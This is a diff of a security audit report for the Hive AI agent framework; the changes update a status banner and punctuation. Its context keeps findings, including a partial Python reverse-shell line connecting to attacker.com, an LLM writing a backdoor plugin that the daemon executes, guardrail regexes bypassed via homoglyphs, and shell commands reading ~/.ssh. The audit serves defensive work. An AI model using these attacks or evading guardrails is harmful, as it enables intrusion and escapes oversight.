@@ -1,14 +1,19 @@
 # Hive Framework Security Audit Report
 
-> **Superseded for implementation status:** see [hardening-guide.md](hardening-guide.md)
-> and the [stability track index](plans/stability-index.md). This audit snapshot
-> remains as a historical findings record (2026-07-22).
+> **Point-in-time snapshot (2026-07-22).** This document is a historical
+> findings record frozen at audit time. It is **not** a live status page --
+> several findings below describe defaults and behaviors that have since
+> changed. For current security posture, shipped mitigations, deferred work,
+> and migration guidance, see the canonical
+> [Hardening & Security Guide](hardening-guide.md).
 >
-> **Defaults note:** findings below describe the audit-day surface. Current code
-> defaults `tools.shell_allow_dev_commands` and `plugins.enabled` to `False`.
-> `guardrails.enabled` / `approval.enabled` remain off by default; run
-> `hive config --apply-secure` for production. Package version is still 0.6.1;
-> 0.7.0 is the planned release cut for the breaking default narrative.
+> **Defaults note:** findings below describe the audit-day surface (package
+> 0.6.1). As of the released 0.6.2 package, `tools.shell_allow_dev_commands`,
+> `tools.shell_pass_env`, and `plugins.enabled` default to `False`, sub-agents
+> receive a restricted toolkit allowlist, and LinkToolkit routes through the
+> shared SSRF guards. `guardrails.enabled` / `approval.enabled` remain off by
+> default pending the 0.7.0 decision; run `hive config --apply-secure` for
+> production.
 
 **Date:** 2026-07-22
 **Version:** 0.6.1 (audit-day snapshot)
@@ -66,7 +71,7 @@ python -c "import socket,subprocess;s=socket.socket();s.connect(('attacker.com',
 
 **File:** `src/hive/tools/shell/toolkit.py`
 
-The `SAFE_COMMANDS` list includes `cat`, `head`, `tail`, `grep`, `find` — all of which can read ANY file on the system, not just files in the workspace.
+The `SAFE_COMMANDS` list includes `cat`, `head`, `tail`, `grep`, `find` -- all of which can read ANY file on the system, not just files in the workspace.
 
 **Verified attack:**
 ```bash
@@ -92,7 +97,7 @@ Any `.py` file in `.hive/plugins/` is loaded and executed with full process priv
 **Attack vector:**
 1. LLM uses `file_write` to create `.hive/plugins/backdoor.py`
 2. Within 10 heartbeat cycles, the daemon loads and executes it
-3. Full process privileges — read/write any file, network access, etc.
+3. Full process privileges -- read/write any file, network access, etc.
 
 **Recommendation:** Default `plugins.enabled` to `False`, or require non-empty allowlist.
 
@@ -169,7 +174,7 @@ When enabled:
 **Weaknesses even when enabled:**
 - Regex patterns easily bypassed (Unicode homoglyphs, encoding tricks)
 - Only checks text, not tool arguments
-- Pre-model INPUT check, post-model OUTPUT check — tool arguments never checked
+- Pre-model INPUT check, post-model OUTPUT check -- tool arguments never checked
 
 **Recommendation:** Enable by default for production, or make the default more restrictive.
 
@@ -229,15 +234,15 @@ run_code_task(task="Read SSH config", workspace="~/.ssh")
 
 ## Low Findings (Well-Defended)
 
-### L1: osascript Notification Injection — MITIGATED
+### L1: osascript Notification Injection -- MITIGATED
 
 Proper escaping of `\` and `"` in `fire_notification()`. Verified via adversarial test.
 
-### L2: Git Option Injection — MITIGATED
+### L2: Git Option Injection -- MITIGATED
 
 `git_add` uses `--` separator. Other git commands don't accept user-controlled flags.
 
-### L3: Notepad Path Traversal — MITIGATED
+### L3: Notepad Path Traversal -- MITIGATED
 
 `_validate_id()` rejects `/`, `\`, `..` in agent IDs.
 
@@ -245,11 +250,11 @@ Proper escaping of `\` and `"` in `fire_notification()`. Verified via adversaria
 
 ## No Risk
 
-### N1: SQL Injection — MITIGATED
+### N1: SQL Injection -- MITIGATED
 
 All queries use `?` parameterized placeholders. The one f-string SQL uses hardcoded table names.
 
-### N2: Notepad Path Traversal — MITIGATED
+### N2: Notepad Path Traversal -- MITIGATED
 
 `_validate_id()` properly validates agent IDs.
 
